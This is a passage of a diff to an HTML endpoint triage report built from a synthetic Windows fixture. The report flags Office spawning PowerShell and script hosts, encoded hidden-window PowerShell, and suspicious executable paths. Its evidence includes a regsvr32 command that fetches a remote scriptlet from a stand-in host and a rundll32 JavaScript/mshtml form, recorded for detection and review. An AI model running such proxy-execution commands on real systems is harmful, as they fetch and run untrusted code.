principal; no SID is inferred from this name.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>state</code></td><td data-label="Meaning"><span>Captured task state; it is not evidence that the task ran.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[0].path_basis</code></td><td data-label="Meaning"><span>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[1].path_basis</code></td><td data-label="Meaning"><span>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[0].executable</code></td><td data-label="Meaning"><span>Original separately collected task executable field.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[1].executable</code></td><td data-label="Meaning"><span>Original separately collected task executable field.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[0].arguments</code></td><td data-label="Meaning"><span>Original task argument string; it was not executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[1].arguments</code></td><td data-label="Meaning"><span>Original task argument string; it was not executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[0].target</code></td><td data-label="Meaning"><span>The explicit executable or supported script target retained from evidence.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[1].target</code></td><td data-label="Meaning"><span>The explicit executable or supported script target retained from evidence.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[0].target_provenance</code></td><td data-label="Meaning"><span>The parser records how the target was obtained without executing it.</span><br><code>&#34;task_action_executable&#34;</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[1].target_provenance</code></td><td data-label="Meaning"><span>The parser records how the target was obtained without executing it.</span><br><code>&#34;powershell_file&#34;</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[0].index</code></td><td data-label="Meaning"><span>Zero-based index of this matching action in captured order.</span><br><code>0</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr><tr><td data-label="Field"><code>actions[1].index</code></td><td data-label="Meaning"><span>Zero-based index of this matching action in captured order.</span><br><code>1</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000006"><code>00000000-0000-0000-0000-000000000006</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000006">00000000-0000-0000-0000-000000000006</a></div><p class="small">Process IDs: none<br>Finding ID: <code>b11b19bc-012b-59a9-bc56-0c61dc82687b</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.12</span><span class="sev low">low</span><h3>PowerShell hidden window<code class="subject">powershell.exe (PID 420)</code></h3><span class="rule">IRS-P002</span></summary>
+<article id="finding-80318a62-4c83-58a6-b14f-05b6a0204841"><h4>Description</h4><p>PowerShell was told to hide its window. Legitimate background automation does this too, so this is a reason to look closer, not a verdict.</p><p>MITRE ATT&amp;CK technique: T1564.003 Hidden Window.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Read the full command line, and the decoded text under IRS-P001 if present.</li><li>Check what started it.</li><li>Look for a matching scheduled task or logon script.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Program</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA= -WindowStyle Hidden</code></dd><dt>Option found</dt><dd><code>-WindowStyle Hidden</code></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a>, <a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a></dd>
+<dt>Connections</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000003">TCP 127.0.0.1:50000, listening</a></dd></dl><p class="muted small context">Listed for context. These are not additional findings. Connections are matched by process ID, which does not prove who opened them.</p>
+<p class="paper small context">Process IDs: 420. Finding ID: 80318a62-4c83-58a6-b14f-05b6a0204841. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>command_line</code></td><td data-label="Meaning"><span>Captured argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr><tr><td data-label="Field"><code>executable</code></td><td data-label="Meaning"><span>Captured executable path; it is not a publisher or signature assertion.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr><tr><td data-label="Field"><code>host_option</code></td><td data-label="Meaning"><span>Parsed PowerShell host option &#39;windowstyle&#39; at argv index 4; its value is shown as captured.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a></div><p class="small">Process IDs: 420<br>Finding ID: <code>80318a62-4c83-58a6-b14f-05b6a0204841</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.13</span><span class="sev low">low</span><h3>Process executable in AppData<code class="subject">example-agent.exe (PID 431)</code></h3><span class="rule">IRS-P007</span></summary>
+<article id="finding-55ecfe38-312d-587e-97ae-4a1560f2527e"><h4>Description</h4><p>The program runs from AppData, outside the usual Local AppData Programs folder and outside TEMP. Legitimate per-user applications often use AppData. Only the path was checked, not the folder&#39;s permissions or whether the program can be trusted.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Identify the application and whether the user installed it.</li><li>Check the file&#39;s signature.</li><li>Look for a startup entry pointing to it.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Program</dt><dd><code>C:\Users\ExampleUser\AppData\Roaming\ExampleVendor\example-agent.exe</code></dd><dt>Why this folder counts</dt><dd><span class="value">The path is inside the AppData folder. Only the path was compared, not the folder&#39;s permissions.</span></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000597">example-agent.exe (PID 431)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd>
+</dl><p class="muted small context">Listed for context. These are not additional findings.</p>
+<p class="paper small context">Process IDs: 431. Finding ID: 55ecfe38-312d-587e-97ae-4a1560f2527e. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>executable</code></td><td data-label="Meaning"><span>Captured executable path required by this location rule.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000597"><code>00000000-0000-0000-0000-000000000597</code></a></td></tr><tr><td data-label="Field"><code>path_basis</code></td><td data-label="Meaning"><span>Classifier basis; this makes no ACL, trust, or existence claim.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000597"><code>00000000-0000-0000-0000-000000000597</code></a></td></tr><tr><td data-label="Field"><code>normalized_path</code></td><td data-label="Meaning"><span>Lexically normalized Windows path derived only from captured context.</span><br><code>&#34;c:\\users\\exampleuser\\appdata\\roaming\\examplevendor\\example-agent.exe&#34;</code></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000597"><code>00000000-0000-0000-0000-000000000597</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000597">00000000-0000-0000-0000-000000000597</a></div><p class="small">Process IDs: 431<br>Finding ID: <code>55ecfe38-312d-587e-97ae-4a1560f2527e</code></p></details></article></details>
+</div>
+</section>
+<section id="coverage"><h2>3. Scope and limitations</h2>
+<ul><li>The evidence describes one point in time. It cannot show programs that had already closed or connections that had already ended.</li><li>Findings come from fixed rules about locations, commands and records. Legitimate software can match them. Commands in a form that the rules do not support are not evaluated.</li><li>A report without findings does not prove that the computer is clean.</li><li>In the table below, zero items means that none were captured within the listed scope. A source that is partial, failed or skipped cannot show that something is absent.</li></ul>
+<div class="table-wrap"><table class="coverage-table stack"><caption>Table 4. Evidence sources</caption><colgroup><col><col><col><col><col></colgroup><thead><tr><th scope="col">Source</th><th scope="col">Status</th><th scope="col" class="num">Items</th><th scope="col" class="num">Issues</th><th scope="col">Scope</th></tr></thead><tbody>
+<tr id="coverage-system"><th scope="row">System</th><td data-label="Status">Finished</td><td data-label="Items" class="num">1</td><td data-label="Issues" class="num">0</td><td data-label="Scope"><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td></tr><tr id="coverage-processes"><th scope="row">Processes</th><td data-label="Status">Finished</td><td data-label="Items" class="num">10</td><td data-label="Issues" class="num">0</td><td data-label="Scope"><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td></tr><tr id="coverage-network"><th scope="row">Network</th><td data-label="Status">Finished</td><td data-label="Items" class="num">2</td><td data-label="Issues" class="num">0</td><td data-label="Scope"><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td></tr><tr id="coverage-users"><th scope="row">Users</th><td data-label="Status">Finished</td><td data-label="Items" class="num">1</td><td data-label="Issues" class="num">0</td><td data-label="Scope"><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td></tr><tr id="coverage-services"><th scope="row">Services</th><td data-label="Status">Finished</td><td data-label="Items" class="num">1</td><td data-label="Issues" class="num">0</td><td data-label="Scope"><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td></tr><tr id="coverage-scheduled_tasks"><th scope="row">Scheduled tasks</th><td data-label="Status">Finished</td><td data-label="Items" class="num">1</td><td data-label="Issues" class="num">0</td><td data-label="Scope"><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td></tr><tr id="coverage-persistence"><th scope="row">Persistence</th><td data-label="Status">Finished</td><td data-label="Items" class="num">3</td><td data-label="Issues" class="num">0</td><td data-label="Scope"><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td></tr>
+</tbody></table></div>
+</section>
+</div>
+<div class="lettered">
+<section id="system"><h2>Appendix A. System and identity</h2>
 <dl>
 <dt>Hostname</dt><dd>EXAMPLE-REVIEW-LAB</dd><dt>Windows version</dt><dd>Windows 11 (synthetic)</dd><dt>Architecture</dt><dd>AMD64</dd><dt>Collector username</dt><dd>EXAMPLE-LAB\ExampleUser</dd><dt>Collector SID</dt><dd>S-1-5-21-100-200-300-1001</dd>
-<dt>Elevated</dt><dd>no</dd><dt>Reported system time</dt><dd>2026-09-17T14:05:00Z (UTC)</dd><dt>Reported boot time</dt><dd>2026-09-17T12:00:00Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd>
+<dt>Elevated</dt><dd>No</dd><dt>Reported system time</dt><dd>2026-09-17 14:05:00 UTC</dd><dt>Reported boot time</dt><dd>2026-09-17 12:00:00 UTC</dd><dt>Observed</dt><dd>2026-09-17 14:05:00 UTC</dd>
 </dl>
-<details><summary>User and session inventory · 1 items</summary><pre>{
+<details><summary>Users and sessions · 1 item</summary><pre>{
   &#34;artifact_id&#34;: &#34;00000000-0000-0000-0000-000000000004&#34;,
   &#34;observed_at&#34;: &#34;2026-09-17T14:05:00Z&#34;,
   &#34;collector&#34;: &#34;users&#34;,
@@ -74,254 +270,21 @@ article h3 { margin:.6rem 0; } details { border-bottom:1px solid var(--line); pa
   &#34;member_of_sid&#34;: null
 }</pre></details>
 </section>
-<section id="findings"><h2>Findings · 13</h2>
-<article id="finding-de00d72e-d9b0-5d29-8cd7-ebbbecee24a0">
-<span class="status high">high</span> <code>IRS-P003</code><h3>Office spawned PowerShell</h3><p>A recognized Office basename directly parented a PowerShell host with a temporally consistent link. Legitimate Office automation can do this; basename evidence does not verify the publisher or establish exploitation.</p>
-<p>MITRE technique: T1059.001 PowerShell</p>
-<h4>What to check next</h4><ol><li>Ask the user which document was open and where it came from.</li><li>Read the PowerShell command line.</li><li>Review its child processes and connections.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a> · PIDs: 410, 420</p>
-<details><summary>Evidence · parent.created_at</summary><p>Captured parent creation time required for a temporally consistent tree link.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000582</code></p><pre>&#34;2026-09-17T14:00:01+00:00&#34;</pre></details><details><summary>Evidence · parent.executable</summary><p>Captured parent identity used for case-insensitive basename matching.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000582</code></p><pre>&#34;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&#34;</pre></details><details><summary>Evidence · child.command_line</summary><p>Captured child argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>[
-  &#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;,
-  &#34;-NoProfile&#34;,
-  &#34;-EncodedCommand&#34;,
-  &#34;VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA=&#34;,
-  &#34;-WindowStyle&#34;,
-  &#34;Hidden&#34;
-]</pre></details><details><summary>Evidence · child.created_at</summary><p>Captured child creation time required for a temporally consistent tree link.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>&#34;2026-09-17T14:00:02+00:00&#34;</pre></details><details><summary>Evidence · child.executable</summary><p>Captured direct-child identity used for basename matching.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>&#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;</pre></details><details><summary>Evidence · relationship</summary><p>The deterministic tree linked both collected records directly.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>&#34;direct child of PID 410&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></dd>
-<dt>Connections</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000003">00000000-0000-0000-0000-000000000003</a></dd></dl>
-</article><article id="finding-d0a3d96b-4c7f-5044-bae5-60629b9f11cb">
-<span class="status high">high</span> <code>IRS-P005</code><h3>Office spawned script host</h3><p>A recognized Office basename directly parented a Windows script host with a temporally consistent link. Legitimate scripted workflows exist; basename evidence does not verify the publisher or characterize script contents.</p>
-<p>MITRE technique: T1059 Command and Scripting Interpreter</p>
-<h4>What to check next</h4><ol><li>Ask which document was open.</li><li>Find the script path in the command line.</li><li>Review the script as text without running it.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">00000000-0000-0000-0000-00000000058e</a> · PIDs: 410, 422</p>
-<details><summary>Evidence · parent.created_at</summary><p>Captured parent creation time required for a temporally consistent tree link.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000582</code></p><pre>&#34;2026-09-17T14:00:01+00:00&#34;</pre></details><details><summary>Evidence · parent.executable</summary><p>Captured parent identity used for case-insensitive basename matching.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000582</code></p><pre>&#34;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&#34;</pre></details><details><summary>Evidence · child.command_line</summary><p>Captured child argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058e</code></p><pre>[
-  &#34;C:\\Windows\\System32\\wscript.exe&#34;,
-  &#34;C:\\IRSnapshotFixtures\\example.vbs&#34;
-]</pre></details><details><summary>Evidence · child.created_at</summary><p>Captured child creation time required for a temporally consistent tree link.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058e</code></p><pre>&#34;2026-09-17T14:00:04+00:00&#34;</pre></details><details><summary>Evidence · child.executable</summary><p>Captured direct-child identity used for basename matching.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058e</code></p><pre>&#34;C:\\Windows\\System32\\wscript.exe&#34;</pre></details><details><summary>Evidence · relationship</summary><p>The deterministic tree linked both collected records directly.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058e</code></p><pre>&#34;direct child of PID 410&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a></dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-e012b803-804d-5d47-8c0d-fab8f6cd0013">
-<span class="status high">high</span> <code>IRS-P009</code><h3>Rundll32 JavaScript/mshtml form</h3><p>Rundll32 used an explicit JavaScript/mshtml RunHTMLApplication form. This rule does not match a normal DLL/export invocation and does not interpret or execute the later script data.</p>
-<p>MITRE technique: T1218.011 Rundll32</p>
-<h4>What to check next</h4><ol><li>Preserve the full command line.</li><li>Check the parent process.</li><li>Review connections and child processes.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-0000000005a1">00000000-0000-0000-0000-0000000005a1</a> · PIDs: 441</p>
-<details><summary>Evidence · command_line</summary><p>Captured argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a1</code></p><pre>[
-  &#34;C:\\Windows\\System32\\rundll32.exe&#34;,
-  &#34;javascript:\&#34;..\\mshtml,RunHTMLApplication\&#34;;/* inert synthetic marker */&#34;
-]</pre></details><details><summary>Evidence · executable</summary><p>Captured executable path; it is not a publisher or signature assertion.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a1</code></p><pre>&#34;C:\\Windows\\System32\\rundll32.exe&#34;</pre></details><details><summary>Evidence · script_pattern</summary><p>The explicit script-oriented pattern occupies argv index 1.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a1</code></p><pre>&#34;javascript:\&#34;..\\mshtml,RunHTMLApplication\&#34;;/* inert synthetic marker */&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-0000000005a1">rundll32.exe (PID 441)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-732dcb11-4857-5f33-a8d4-367d7b77d400">
-<span class="status high">high</span> <code>IRS-P010</code><h3>Regsvr32 remote scriptlet form</h3><p>Regsvr32 combined a remote /i: argument with scrobj.dll. Normal local component registration does not satisfy this form; the evidence still does not prove execution.</p>
-<p>MITRE technique: T1218.010 Regsvr32</p>
-<h4>What to check next</h4><ol><li>Record the remote address without opening it.</li><li>Check the parent process and user.</li><li>Search proxy or DNS logs for it.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-0000000005a2">00000000-0000-0000-0000-0000000005a2</a> · PIDs: 442</p>
-<details><summary>Evidence · scriptlet_target</summary><p>A separate target token has the exact Windows basename scrobj.dll.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a2</code></p><pre>&#34;scrobj.dll&#34;</pre></details><details><summary>Evidence · command_line</summary><p>Captured argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a2</code></p><pre>[
-  &#34;C:\\Windows\\System32\\regsvr32.exe&#34;,
-  &#34;/s&#34;,
-  &#34;/n&#34;,
-  &#34;/u&#34;,
-  &#34;/i:https://scripts.example.invalid/example.sct&#34;,
-  &#34;scrobj.dll&#34;
-]</pre></details><details><summary>Evidence · executable</summary><p>Captured executable path; it is not a publisher or signature assertion.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a2</code></p><pre>&#34;C:\\Windows\\System32\\regsvr32.exe&#34;</pre></details><details><summary>Evidence · remote_install_argument</summary><p>Inline /i: argument contains a standalone HTTP(S) value.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a2</code></p><pre>&#34;/i:https://scripts.example.invalid/example.sct&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-0000000005a2">regsvr32.exe (PID 442)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-087fc8b0-f6eb-5e91-ab72-1f2040a3ac3a">
-<span class="status high">high</span> <code>IRS-R003</code><h3>Service executable in a user-writable directory</h3><p>A service command&#39;s explicit executable is in a conventional user-writable location identified from captured roots. This lexical heuristic does not establish an exploitable ACL or malicious service; development tools and per-user service software are plausible benign explanations.</p>
-<p>MITRE technique: T1543.003 Windows Service</p>
-<h4>What to check next</h4><ol><li>Identify the product that installed it.</li><li>Check the file&#39;s signature and folder permissions.</li><li>Review the service account and start type.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000005">00000000-0000-0000-0000-000000000005</a> · PIDs: none</p>
-<details><summary>Evidence · username</summary><p>Captured service account name; no SID or privilege is inferred.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;LocalSystem&#34;</pre></details><details><summary>Evidence · name</summary><p>Captured service name.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;ExampleService&#34;</pre></details><details><summary>Evidence · startup_type</summary><p>Captured service startup type.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;automatic&#34;</pre></details><details><summary>Evidence · status</summary><p>Captured service status; it is not installation-time evidence.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;stopped&#34;</pre></details><details><summary>Evidence · path_basis</summary><p>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;The normalized path is within a captured local_appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;</pre></details><details><summary>Evidence · command</summary><p>Original service command; it was not executed or rewritten.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;\&#34;C:\\Users\\ExampleUser\\AppData\\Local\\ExampleVendor\\example-service.exe\&#34; --synthetic&#34;</pre></details><details><summary>Evidence · interpreted_target</summary><p>The explicit executable or supported script target retained from evidence.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;C:\\Users\\ExampleUser\\AppData\\Local\\ExampleVendor\\example-service.exe&#34;</pre></details><details><summary>Evidence · target_provenance</summary><p>The parser records how the target was obtained without executing it.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000005</code></p><pre>&#34;raw_command_executable&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd>none</dd><dt>Ancestors</dt><dd>none</dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-44f7d2e3-c5b2-5a8b-8c27-d6804ddf5759">
-<span class="status medium">medium</span> <code>IRS-P001</code><h3>PowerShell encoded command</h3><p>A PowerShell host EncodedCommand option obscures casual inspection of the command. Legitimate automation can also use encoded commands, so review the surrounding workflow.</p>
-<p>MITRE technique: T1027.010 Command Obfuscation</p>
-<h4>What to check next</h4><ol><li>Read the decoded command and note any URLs, files or accounts.</li><li>Check the parent process and user.</li><li>Ask the owner whether a management tool or script runs it.</li></ol>
-<h4>Decoded command</h4><p class="note"><strong>Do not paste into PowerShell.</strong> Decoded from the captured command line. Not executed by IRSnapshot. This does not show that it ran, or that it is all that ran. May contain passwords; review before sharing.</p>
-<pre>
-Write-Output &#34;Synthetic fixture only&#34;</pre>
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a> · PIDs: 420</p>
-<details><summary>Evidence · command_line</summary><p>Captured argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>[
-  &#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;,
-  &#34;-NoProfile&#34;,
-  &#34;-EncodedCommand&#34;,
-  &#34;VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA=&#34;,
-  &#34;-WindowStyle&#34;,
-  &#34;Hidden&#34;
-]</pre></details><details><summary>Evidence · executable</summary><p>Captured executable path; it is not a publisher or signature assertion.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>&#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;</pre></details><details><summary>Evidence · host_option</summary><p>Parsed PowerShell host option &#39;encodedcommand&#39; at argv index 2; its value is shown as captured.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>[
-  &#34;-EncodedCommand&#34;,
-  &#34;VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA=&#34;
-]</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a>, <a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a></dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000003">00000000-0000-0000-0000-000000000003</a></dd></dl>
-</article><article id="finding-8e8092df-9ef3-5c75-a7bb-83458a7fc9b7">
-<span class="status medium">medium</span> <code>IRS-P004</code><h3>Office spawned command shell</h3><p>A recognized Office basename directly parented cmd.exe with a temporally consistent link. Legitimate Office automation can launch a shell; basename evidence does not verify the publisher or establish exploitation.</p>
-<p>MITRE technique: T1059.003 Windows Command Shell</p>
-<h4>What to check next</h4><ol><li>Ask which document or add-in was in use.</li><li>Read the cmd command line.</li><li>Review what cmd started.</li></ol>
-
